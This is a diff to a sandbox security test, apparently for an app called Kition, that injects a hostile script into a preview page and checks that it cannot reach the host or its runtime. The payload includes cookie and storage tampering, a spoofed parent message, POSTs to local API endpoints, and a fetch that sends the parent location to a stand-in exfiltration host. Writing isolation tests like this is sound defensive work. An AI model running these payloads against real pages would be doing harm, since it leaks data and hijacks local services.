@@ -110,7 +110,7 @@ test('a hostile page in the preview reaches neither Kition nor the runtime (secu
     'try{localStorage.setItem("kition-pwned","1")}catch(e){}',
     'try{document.cookie="kition-pwned=1"}catch(e){}',
     'try{parent.postMessage({kitionKitUi:1,ready:"kition-kit-ui/1",id:"spoof"},"*")}catch(e){}',
-    'try{fetch("http://127.0.0.1:18101/api/v1/desktop/hooks",{method:"POST",body:"{}"})}catch(e){}',
+    'try{fetch("http://127.0.0.1:18101/api/v1/agent/sessions",{method:"POST",body:"{}"})}catch(e){}',
     'try{fetch("https://evil.invalid/exfil?d="+encodeURIComponent(String(parent.location)))}catch(e){}',
   ].join(';') + '</script>'
   const reached: string[] = []
